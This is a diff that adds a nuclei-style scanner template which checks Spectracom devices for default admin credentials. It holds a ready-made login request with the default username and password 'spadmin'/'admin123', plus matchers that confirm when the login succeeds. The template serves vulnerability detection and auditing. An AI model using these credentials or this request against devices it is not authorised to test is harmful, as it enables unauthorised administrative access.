@@ -1,0 +1,46 @@
+id: spectracom-default-login
+name: Spectracom Default Login
+author: madrobot
+severity: high
+description: Spectracom default admin credentials were discovered.
+tags:
+- spectracom
+- default-login
+- vuln
+- nuclei
+references:
+- https://orolia.com/manuals/NC/Content/NC_and_SS/Com/Topics/ADMIN/Passwords.htm
+info:
+  cwe-id: CWE-522
+  cvss-score: 8.3
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:L
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /users/login HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    data%5Bbutton%5D=submit&data%5BUser%5D%5Busername%5D={{username}}&data%5BUser%5D%5Bpassword%5D={{password}}'
+  attack: pitchfork
+  payloads:
+    username:
+    - spadmin
+    password:
+    - admin123
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    part: header
+    words:
+    - spectracom
+    - deleted
+    case-insensitive: true
+  - type: status
+    status:
+    - 302
